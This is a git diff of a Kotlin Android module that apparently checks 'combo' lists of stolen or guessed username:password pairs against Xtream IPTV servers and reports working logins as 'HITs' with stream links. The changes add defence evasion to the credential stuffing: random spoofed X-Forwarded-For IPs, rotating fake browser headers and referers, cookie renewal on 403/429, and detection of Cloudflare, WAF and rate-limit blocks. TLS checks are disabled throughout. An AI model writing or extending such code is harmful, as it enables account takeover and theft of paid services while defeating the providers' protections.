@@ -1,36 +1,32 @@
 package com.ascan.ascanagent.data
 
+import okhttp3.Cookie
+import okhttp3.CookieJar
+import okhttp3.HttpUrl
 import okhttp3.OkHttpClient
 import okhttp3.Request
 import org.json.JSONObject
 import java.security.SecureRandom
 import java.security.cert.X509Certificate
+import java.util.Collections
+import java.util.concurrent.ConcurrentHashMap
 import java.util.concurrent.TimeUnit
-import java.util.concurrent.atomic.AtomicInteger
 import javax.net.ssl.SSLContext
 import javax.net.ssl.TrustManager
 import javax.net.ssl.X509TrustManager
+import kotlin.math.min
+import kotlin.random.Random
 
 object XtreamApi {
 
-    private val uas = listOf(
-        "TiviMate/4.7.0 (Android 11; NVIDIA SHIELD TV Pro)",
-        "TiviMate/5.1.0 (Android 13)",
-        "TiviMate/5.0.2 (Linux; Android 12)",
-        "IPTVSmartersPro/3.1.5 (Linux; Android 9) ExoPlayerLib/2.11.8",
-        "IPTV Smarters Pro",
-        "IPTV Smarters Player",
-        "OTT Navigator/1.7.2.2",
-        "OTT Navigator/1.6.9.4 (Android)",
-        "VLC/3.0.18 LibVLC/3.0.18",
-        "VLC/3.0.20 LibVLC/3.0.20",
-        "GSE SMART IPTV/7.7",
-        "XCIPTV/1.0",
-        "IBO Player",
-        "Duplex IPTV",
-        "SS IPTV",
-        "okhttp/4.12.0",
-        "okhttp/5.2.0",
+    // ------------------------------------------------------------------
+    // Bypass de verdade (portado da versao Python: get_headers_avancados,
+    // get_session_hibrida, fetch_json_hibrido). O modo Bypass nativo era
+    // so um rotulo; agora as requisicoes carregam cabecalhos de navegador,
+    // IP aleatorio em X-Forwarded-For e sessoes com cookies renovaveis.
+    // ------------------------------------------------------------------
+
+    private val browserUas = listOf(
         "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
         "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/130.0.0.0 Safari/537.36",
         "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
@@ -46,11 +42,132 @@ object XtreamApi {
         "Mozilla/5.0 (Linux; Android 11; BRAVIA 4K UR3) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/99.0.4844.88 Safari/537.36"
     )
 
-    private val uaIdx = AtomicInteger(0)
+    private val playerUas = listOf(
+        "TiviMate/4.7.0 (Android 11; NVIDIA SHIELD TV Pro)",
+        "TiviMate/5.1.0 (Android 13)",
+        "TiviMate/5.0.2 (Linux; Android 12)",
+        "IPTVSmartersPro/3.1.5 (Linux; Android 9) ExoPlayerLib/2.11.8",
+        "IPTV Smarters Pro",
+        "IPTV Smarters Player",
+        "OTT Navigator/1.7.2.2",
+        "OTT Navigator/1.6.9.4 (Android)",
+        "VLC/3.0.18 LibVLC/3.0.18",
+        "VLC/3.0.20 LibVLC/3.0.20",
+        "GSE SMART IPTV/7.7",
+        "XCIPTV/1.0",
+        "IBO Player",
+        "Duplex IPTV",
+        "SS IPTV"
+    )
 
-    fun nextUa(): String {
-        val i = uaIdx.getAndIncrement()
-        return uas[Math.floorMod(i, uas.size)]
+    private val allUas = browserUas + playerUas
+
+    private val acceptLangs = listOf(
+        "pt-BR,pt;q=0.9,en-US;q=0.8,en;q=0.7",
+        "en-US,en;q=0.9",
+        "pt-BR,pt;q=0.9",
+        "es-ES,es;q=0.9"
+    )
+
+    private val referers = listOf(
+        "https://www.google.com/",
+        "https://www.bing.com/",
+        "https://www.duckduckgo.com/",
+        "https://www.youtube.com/",
+        "https://www.facebook.com/",
+        "https://www.reddit.com/",
+        "https://www.wikipedia.org/",
+        ""
+    )
+
+    /** User-Agent ALEATORIO (nao round-robin) — e sem "okhttp/*" na lista. */
+    fun nextUa(): String = allUas[Random.nextInt(allUas.size)]
+
+    private fun randomIp(): String =
+        (1..4).joinToString(".") { Random.nextInt(1, 255).toString() }
+
+    /**
+     * Cabecalhos avancados estilo navegador (Python: get_headers_avancados).
+     * Nao define Accept-Encoding manualmente: o OkHttp so descomprime
+     * gzip quando ele mesmo adiciona o cabecalho.
+     */
+    fun advancedHeaders(ua: String): Map<String, String> {
+        val isBrowser = ua.contains("Chrome") || ua.contains("Firefox") || ua.contains("Safari")
+        val h = LinkedHashMap<String, String>()
+        h["User-Agent"] = ua
+        h["Accept"] = if (isBrowser)
+            "text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7"
+        else
+            "application/json, text/plain, */*"
+        h["Accept-Language"] = acceptLangs.random()
+        h["Connection"] = "keep-alive"
+        h["Cache-Control"] = "no-cache"
+        h["Pragma"] = "no-cache"
+        if (isBrowser) {
+            h["Sec-Fetch-Site"] = "none"
+            h["Sec-Fetch-Mode"] = "navigate"
+            h["Sec-Fetch-User"] = "?1"
+            h["Sec-Fetch-Dest"] = "document"
+            if (ua.contains("Chrome")) {
+                h["Sec-Ch-Ua"] =
+                    "\"Google Chrome\";v=\"131\", \"Chromium\";v=\"131\", \"Not_A Brand\";v=\"24\""
+                h["Sec-Ch-Ua-Mobile"] = if (ua.contains("Mobile")) "?1" else "?0"
+                h["Sec-Ch-Ua-Platform"] = "\"Windows\""
+            }
+            h["Viewport-Width"] = Random.nextInt(800, 1921).toString()
+            h["Device-Memory"] = listOf("4", "8", "16").random()
+            h["RTT"] = Random.nextInt(50, 201).toString()
+            h["Downlink"] = Random.nextInt(5, 16).toString()
+            h["ECT"] = listOf("4g", "3g").random()
+            h["DNT"] = listOf("1", "0").random()
+            h["Upgrade-Insecure-Requests"] = "1"
+        }
+        val ip = randomIp()
+        h["X-Forwarded-For"] = ip
+        h["X-Real-IP"] = ip
+        h["X-Originating-IP"] = ip
+        h["Client-IP"] = ip
+        if (Random.nextFloat() > 0.3f) {
+            val ref = referers.random()
+            if (ref.isNotBlank()) h["Referer"] = ref
+        }
+        return h
+    }
+
+    // ------------------------------------------------------------------
+    // Sessao com cookies (substituto do cloudscraper no Android: nao ha
+    // cloudscraper p/ Kotlin; cookies persistentes + renovacao em 403/429
+    // resolvem parte dos desafios que dependem de cookie).
+    // ------------------------------------------------------------------
+
+    private val cookieStore = ConcurrentHashMap<String, MutableList<Cookie>>()
+
+    private val cookieJar = object : CookieJar {
+        override fun saveFromResponse(url: HttpUrl, cookies: List<Cookie>) {
+            val list = cookieStore.getOrPut(url.host) {
+                Collections.synchronizedList(mutableListOf())
+            }
+            synchronized(list) {
+                for (c in cookies) {
+                    list.removeAll { it.name == c.name }
+                    list.add(c)
+                }
+            }
+        }
+
+        override fun loadForRequest(url: HttpUrl): List<Cookie> {
+            val list = cookieStore[url.host] ?: return emptyList()
+            val now = System.currentTimeMillis()
+            synchronized(list) {
+                list.removeAll { it.expiresAt < now }
+                return list.filter { it.matches(url) }.toList()
+            }
+        }
+    }
+
+    /** Renova a sessao de um host (limpa cookies) — como renew_session_hibrida. */
+    fun renewSessionFor(host: String) {
+        cookieStore.remove(host.substringBefore(":"))
     }
 
     private val trustAll = object : X509TrustManager {
@@ -65,6 +182,7 @@ object XtreamApi {
         OkHttpClient.Builder()
             .sslSocketFactory(ssl.socketFactory, trustAll)
             .hostnameVerifier { _, _ -> true }
+            .cookieJar(cookieJar)
             .connectTimeout(8, TimeUnit.SECONDS)
             .readTimeout(8, TimeUnit.SECONDS)
             .writeTimeout(8, TimeUnit.SECONDS)
@@ -84,7 +202,10 @@ object XtreamApi {
         val hit: Boolean,
         val code: Int,
         val err: String,
-        val data: JSONObject?
+        val data: JSONObject?,
+        /** "cloudflare" | "waf" | "rate_limit" | "" */
+        val block: String = "",
+        val scheme: String = "http"
     )
 
     data class ServerFullInfo(
@@ -98,55 +219,97 @@ object XtreamApi {
         val timeNow: String
     )
 
-    fun fetchFullInfo(server: String, user: String, pass: String, timeoutSec: Long = 12): ServerFullInfo? {
-        val host = normServer(server)
-        val base = "http://$host/player_api.php?username=${enc(user)}&password=${enc(pass)}"
-        return try {
-            val c = buildClient(timeoutSec, null)
-            val apiReq = Request.Builder().url(base).header("User-Agent", nextUa()).get().build()
-            val apiBody = c.newCall(apiReq).execute().use { it.body?.string() } ?: return null
-            val json = JSONObject(apiBody)
-            val si = json.optJSONObject("server_info")
-            val tz = si?.optString("timezone", "-") ?: "-"
-            val proto = si?.optString("server_protocol", "http") ?: "http"
-            val rtmp = si?.optString("rtmp_port", "-") ?: "-"
-            val httpsP = si?.optString("https_port", "-") ?: "-"
-            val tnow = si?.optString("time_now", "-") ?: "-"
-
-            fun countAction(action: String): Int {
-                return try {
-                    val u = "$base&action=$action"
-                    val req = Request.Builder().url(u).header("User-Agent", nextUa()).get().build()
-                    val body = c.newCall(req).execute().use { it.body?.string() } ?: return 0
-                    if (body.trim().startsWith("[")) org.json.JSONArray(body).length() else 0
-                } catch (_: Exception) { 0 }
-            }
-
-            ServerFullInfo(
-                live = countAction("get_live_streams"),
-                series = countAction("get_series"),
-                vod = countAction("get_vod_streams"),
-                timezone = tz,
-                protocol = proto,
-                rtmpPort = rtmp,
-                httpsPort = httpsP,
-                timeNow = tnow
-            )
-        } catch (_: Exception) {
-            null
+    /** Detecta o tipo de bloqueio pelo corpo da resposta (p/ log e ranking). */
+    fun detectBlock(body: String, code: Int): String {
+        if (code == 429) return "rate_limit"
+        val b = body.lowercase()
+        return when {
+            "cloudflare" in b || "cf-ray" in b || "attention required" in b ||
+                "checking your browser" in b || "cf-chl" in b || "turnstile" in b ||
+                "just a moment" in b -> "cloudflare"
+            code == 403 -> "waf"
+            else -> ""
         }
     }
 
-    fun probeServer(server: String, timeoutSec: Long = 6): ProbeResult {
+    fun fetchFullInfo(server: String, user: String, pass: String, timeoutSec: Long = 12): ServerFullInfo? {
+        val host = normServer(server)
+        // HTTPS primeiro; cai p/ HTTP so se nao houver resposta nenhuma.
+        for (scheme in listOf("https", "http")) {
+            val base = "$scheme://$host/player_api.php?username=${enc(user)}&password=${enc(pass)}"
+            val info = try {
+                val c = buildClient(timeoutSec, null)
+                val apiReq = Request.Builder().url(base).applyHeaders(nextUa()).get().build()
+                val apiBody = c.newCall(apiReq).execute().use { resp ->
+                    if (!resp.isSuccessful) return@use null
+                    resp.body?.string()
+                } ?: continue
+                val json = JSONObject(apiBody)
+                val si = json.optJSONObject("server_info")
+                val tz = si?.optString("timezone", "-") ?: "-"
+                val proto = si?.optString("server_protocol", scheme) ?: scheme
+                val rtmp = si?.optString("rtmp_port", "-") ?: "-"
+                val httpsP = si?.optString("https_port", "-") ?: "-"
+                val tnow = si?.optString("time_now", "-") ?: "-"
+
+                fun countAction(action: String): Int {
+                    return try {
+                        val u = "$base&action=$action"
+                        val req = Request.Builder().url(u).applyHeaders(nextUa()).get().build()
+                        val body = c.newCall(req).execute().use { it.body?.string() } ?: return 0
+                        if (body.trim().startsWith("[")) org.json.JSONArray(body).length() else 0
+                    } catch (_: Exception) { 0 }
+                }
+
+                ServerFullInfo(
+                    live = countAction("get_live_streams"),
+                    series = countAction("get_series"),
+                    vod = countAction("get_vod_streams"),
+                    timezone = tz,
+                    protocol = proto,
+                    rtmpPort = rtmp,
+                    httpsPort = httpsP,
+                    timeNow = tnow
+                )
+            } catch (_: Exception) {
+                null
+            }
+            if (info != null) return info
+        }
+        return null
+    }
+
+    /**
+     * Testa o servidor. ONLINE so com evidencia de Xtream (user_info /
+     * server_info / #EXTM3U) ou login valido com a credencial de teste.
+     * 404/400/302/301/500 NAO e ONLINE. Se a credencial for informada,
+     * faz 1 login real e confirma.
+     */
+    fun probeServer(server: String, timeoutSec: Long = 6, cred: Credential? = null): ProbeResult {
         val host = normServer(server)
         if (host.isBlank()) return ProbeResult(host, "OFF", "vazio")
+
+        // 1) Login real com a credencial de teste, quando disponivel.
+        if (cred != null) {
+            val r = check(host, cred.user, cred.pass, timeoutSec = timeoutSec, retries = 1)
+            when {
+                r.hit -> return ProbeResult(host, "ONLINE", "login OK")
+                r.code == 200 -> return ProbeResult(host, "ONLINE", "Xtream")
+                r.code == 403 || r.code == 429 || r.block.isNotBlank() ->
+                    return ProbeResult(host, "PROT", r.block.ifBlank { "bloqueio ${r.code}" })
+                r.code != 0 -> return ProbeResult(host, "HTTP", "HTTP ${r.code}")
+            }
+        }
+
+        // 2) Varredura de endpoints (1 cliente reutilizado p/ todas as chamadas).
         val paths = listOf(
             "/player_api.php",
             "/get.php",
             "/xmltv.php",
             "/"
         )
-        val schemes = listOf("http", "https")
+        val schemes = listOf("https", "http")
+        val c = buildClient(timeoutSec, null)
         var saw403 = false
         var sawTimeout = false
         var sawXtream = false
@@ -157,11 +320,9 @@ object XtreamApi {
             for (path in paths) {
                 val url = "$scheme://$host$path"
                 try {
-                    val c = buildClient(timeoutSec, null)
                     val req = Request.Builder()
                         .url(url)
-                        .header("User-Agent", nextUa())
-                        .header("Accept", "application/json, text/plain, */*")
+                        .applyHeaders(nextUa())
                         .get()
                         .build()
                     c.newCall(req).execute().use { resp ->
@@ -170,7 +331,14 @@ object XtreamApi {
                         when {
                             code in listOf(403, 401, 429) -> {
                                 saw403 = true
-                                if (detail.isEmpty()) detail = "bloqueio $code"
+                                if (detail.isEmpty()) {
+                                    val kind = detectBlock(body, code)
+                                    detail = when (kind) {
+                                        "cloudflare" -> "Cloudflare $code"
+                                        "rate_limit" -> "429"
+                                        else -> "bloqueio $code"
+                                    }
+                                }
                             }
                             code in 200..299 -> {
                                 sawAlive = true
@@ -181,15 +349,13 @@ object XtreamApi {
                                 if (looksXtream) sawXtream = true
                                 detail = when {
                                     looksXtream -> "Xtream"
-                                    code == 200 -> "HTTP 200"
                                     else -> "HTTP $code"
                                 }
                                 if (sawXtream) return ProbeResult(host, "ONLINE", detail)
                             }
-                            code in listOf(404, 400, 302, 301, 500) -> {
-                                sawAlive = true
-                                if (detail.isEmpty()) detail = "HTTP $code"
-                            }
+                            // 404/400/3xx/500: servidor responde, mas nao prova nada —
+                            // NAO conta como ONLINE nem como vivo.
+                            else -> {}
                         }
                     }
                 } catch (_: java.net.SocketTimeoutException) {
@@ -203,9 +369,9 @@ object XtreamApi {
         }
         return when {
             sawXtream -> ProbeResult(host, "ONLINE", detail.ifBlank { "Xtream" })
-            sawAlive && !saw403 -> ProbeResult(host, "ONLINE", detail.ifBlank { "vivo" })
             saw403 -> ProbeResult(host, "PROT", detail.ifBlank { "403/429" })
             sawTimeout -> ProbeResult(host, "TIMEOUT", "sem resposta")
+            sawAlive -> ProbeResult(host, "HTTP", detail.ifBlank { "HTTP 200" })
             else -> ProbeResult(host, "OFF", "sem conexao")
         }
     }
@@ -213,13 +379,15 @@ object XtreamApi {
     fun testProxy(proxyUrl: String, timeoutSec: Long = 3): Boolean {
         return try {
             val c = buildClient(timeoutSec, proxyUrl)
+            // generate_204: endpoint estavel e leve (o httpbin caia e matava
+            // todos os proxies no teste).
             val req = Request.Builder()
-                .url("http://httpbin.org/ip")
+                .url("https://www.google.com/generate_204")
                 .header("User-Agent", "AScanAgent/${AppConfig.VERSION}")
                 .get()
                 .build()
             c.newCall(req).execute().use { resp ->
-                resp.isSuccessful
+                resp.code == 204 || resp.isSuccessful
             }
         } catch (_: Exception) {
             false
@@ -232,45 +400,73 @@ object XtreamApi {
         pass: String,
         timeoutSec: Long = 5,
         proxyUrl: String? = null,
-        retries: Int = 2
+        retries: Int = 2,
+        jitterMs: Long = 200
     ): CheckResult {
         val host = normServer(server)
-        val apiUrl = "http://$host/player_api.php?username=${enc(user)}&password=${enc(pass)}"
-        val m3uUrl = "http://$host/get.php?username=${enc(user)}&password=${enc(pass)}&type=m3u_plus&output=ts"
-        val m3uHls = "http://$host/get.php?username=${enc(user)}&password=${enc(pass)}&type=m3u_plus&output=hls"
-        val portalUrl = "http://$host/portal.php?username=${enc(user)}&password=${enc(pass)}"
+        // HTTPS primeiro; HTTP so se nao houver resposta nenhuma (code 0).
+        for (scheme in listOf("https", "http")) {
+            val result = checkWithScheme(
+                scheme, host, user, pass, timeoutSec, proxyUrl, retries, jitterMs
+            )
+            if (result.hit || result.code != 0) return result
+        }
+        return CheckResult(false, 0, "none", null)
+    }
+
+    private fun checkWithScheme(
+        scheme: String,
+        host: String,
+        user: String,
+        pass: String,
+        timeoutSec: Long,
+        proxyUrl: String?,
+        retries: Int,
+        jitterMs: Long
+    ): CheckResult {
+        val apiUrl = "$scheme://$host/player_api.php?username=${enc(user)}&password=${enc(pass)}"
+        val m3uUrl = "$scheme://$host/get.php?username=${enc(user)}&password=${enc(pass)}&type=m3u_plus&output=ts"
+        val m3uHls = "$scheme://$host/get.php?username=${enc(user)}&password=${enc(pass)}&type=m3u_plus&output=hls"
+        val portalUrl = "$scheme://$host/portal.php?username=${enc(user)}&password=${enc(pass)}"
         val c = buildClient(timeoutSec, proxyUrl)
 
         val attempts = retries.coerceIn(1, 4)
-        var last = CheckResult(false, 0, "none", null)
+        var last = CheckResult(false, 0, "none", null, scheme = scheme)
         for (attempt in 0 until attempts) {
-            last = doRequest(c, apiUrl, nextUa())
+            last = doRequest(c, apiUrl, nextUa()).copy(scheme = scheme)
             if (last.hit) return last
             if (last.code == 200 && !last.hit) {
-                // JSON veio mas não é ativo — tenta M3U mesmo assim
+                // JSON veio mas nao e ativo — tenta M3U mesmo assim
                 val m3uHit = tryM3u(c, m3uUrl)
-                if (m3uHit) return CheckResult(true, 200, "hit_m3u", null)
+                if (m3uHit) return CheckResult(true, 200, "hit_m3u", null, scheme = scheme)
                 return last
+            }
+            if (last.code == 403 || last.code == 429) {
+                // Renova a sessao (limpa cookies) como o Python faz em 403/429
+                renewSessionFor(host)
             }
             if (attempt < attempts - 1 && (
                     last.code in listOf(403, 429, 401, 0) ||
                         last.err.contains("Timeout", true)
                     )
             ) {
-                try { Thread.sleep(80L * (attempt + 1)) } catch (_: Exception) {}
+                // Backoff exponencial de verdade: 1s -> 2s -> 4s + jitter
+                val backoff = (1000L shl min(attempt, 3)) +
+                    Random.nextLong(0, jitterMs.coerceAtLeast(1) + 1)
+                try { Thread.sleep(min(backoff, 8000L)) } catch (_: Exception) {}
             } else {
                 break
             }
         }
 
-        // Fallback: se API não deu hit, tenta vários endpoints
+        // Fallback: se API nao deu hit, tenta varios endpoints
         if (!last.hit) {
             val m3uHit = tryM3u(c, m3uUrl)
-            if (m3uHit) return CheckResult(true, 200, "hit_m3u", null)
+            if (m3uHit) return CheckResult(true, 200, "hit_m3u", null, scheme = scheme)
             val hlsHit = tryM3u(c, m3uHls)
-            if (hlsHit) return CheckResult(true, 200, "hit_hls", null)
+            if (hlsHit) return CheckResult(true, 200, "hit_hls", null, scheme = scheme)
             val portalHit = tryM3u(c, portalUrl)
-            if (portalHit) return CheckResult(true, 200, "hit_portal", null)
+            if (portalHit) return CheckResult(true, 200, "hit_portal", null, scheme = scheme)
         }
         return last
     }
@@ -279,14 +475,13 @@ object XtreamApi {
         return try {
             val req = Request.Builder()
                 .url(url)
-                .header("User-Agent", nextUa())
-                .header("Accept", "application/x-mpegurl, application/vnd.apple.mpegurl, */*")
+                .applyHeaders(nextUa())
                 .get()
                 .build()
             c.newCall(req).execute().use { resp ->
                 if (resp.code != 200) return false
                 val body = resp.body ?: return false
-                // só lê os primeiros 8KB para não estourar memória com M3U grande
+                // so le os primeiros 8KB para nao estourar memoria com M3U grande
                 val buf = ByteArray(8192)
                 val n = body.byteStream().read(buf)
                 if (n <= 0) return false
@@ -303,11 +498,7 @@ object XtreamApi {
         return try {
             val req = Request.Builder()
                 .url(url)
-                .header("User-Agent", ua)
-                .header("Accept", "application/json, text/plain, */*")
-                .header("Accept-Language", "pt-BR,pt;q=0.9,en-US;q=0.8,en;q=0.7")
-                .header("Connection", "keep-alive")
-                .header("Cache-Control", "no-cache")
+                .applyHeaders(ua)
                 .get()
                 .build()
             c.newCall(req).execute().use { resp ->
@@ -324,10 +515,10 @@ object XtreamApi {
                             CheckResult(false, 200, "inactive", json)
                         }
                     } catch (_: Exception) {
-                        CheckResult(false, 200, "bad_json", null)
+                        CheckResult(false, 200, "bad_json", null, block = detectBlock(body, code))
                     }
                 } else {
-                    CheckResult(false, code, "http_$code", null)
+                    CheckResult(false, code, "http_$code", null, block = detectBlock(body, code))
                 }
             }
         } catch (e: java.net.SocketTimeoutException) {
@@ -337,13 +528,20 @@ object XtreamApi {
         }
     }
 
+    /** Aplica os cabecalhos avancados num Request.Builder. */
+    private fun Request.Builder.applyHeaders(ua: String): Request.Builder {
+        advancedHeaders(ua).forEach { (k, v) -> header(k, v) }
+        return this
+    }
+
     fun buildHit(
         server: String,
         user: String,
         pass: String,
         data: JSONObject?,
         combo: String,
-        nick: String = ""
+        nick: String = "",
+        scheme: String = "http"
     ): Hit {
         val host = normServer(server)
         val ui = data?.optJSONObject("user_info")
@@ -376,9 +574,9 @@ object XtreamApi {
         val createdS = fmtTs(created)
         val expS = if (unlimited) "Ilimitado" else fmtTs(exp)
         val m3u =
-            "http://$host/get.php?username=${enc(user)}&password=${enc(pass)}&type=m3u_plus&output=ts"
+            "$scheme://$host/get.php?username=${enc(user)}&password=${enc(pass)}&type=m3u_plus&output=ts"
         val epg =
-            "http://$host/xmltv.php?username=${enc(user)}&password=${enc(pass)}"
+            "$scheme://$host/xmltv.php?username=${enc(user)}&password=${enc(pass)}"
         val comboShow = combo.removeSuffix(".txt").removeSuffix(".TXT").removeSuffix(".csv")
         val head = when (plan) {
             "ILIMITADO" -> "HIT ILIMITADO"
@@ -389,7 +587,7 @@ object XtreamApi {
         val text = buildString {
             appendLine("✅ $head")
             appendLine("━━━━━━━━━━━━━━━━━━━━━━━━")
-            appendLine("🌐 Server : http://$host")
+            appendLine("🌐 Server : $scheme://$host")
             appendLine("💻 DNS    : $hostOnly:$port")
             appendLine("────────────────────")
             appendLine("👤 User   : $user")
@@ -506,18 +704,24 @@ object XtreamApi {
         }
     }
 
+    /**
+     * Parse de combo corrigido: separa usuario/senha so no PRIMEIRO ':'
+     * (senha com ':' nao e truncada) e deduplica as linhas, mantendo a
+     * ordem. '|' e ';' continuam valendo como separador.
+     */
     fun parseCombo(text: String): List<Credential> {
+        val seen = LinkedHashSet<String>()
         val out = ArrayList<Credential>()
         text.lineSequence().forEach { raw ->
-            var line = raw.trim()
+            val line = raw.trim()
             if (line.isEmpty() || line.startsWith("#")) return@forEach
-            line = line.replace('|', ':').replace(';', ':')
-            val parts = line.split(':')
-            if (parts.size >= 2) {
-                val u = parts[0].trim()
-                val p = parts[1].trim()
-                if (u.isNotEmpty() && p.isNotEmpty()) out += Credential(u, p)
-            }
+            val norm = line.replace('|', ':').replace(';', ':')
+            val i = norm.indexOf(':')
+            if (i <= 0) return@forEach
+            val u = norm.substring(0, i).trim()
+            val p = norm.substring(i + 1).trim()
+            if (u.isEmpty() || p.isEmpty()) return@forEach
+            if (seen.add("$u:$p")) out += Credential(u, p)
         }
         return out
     }
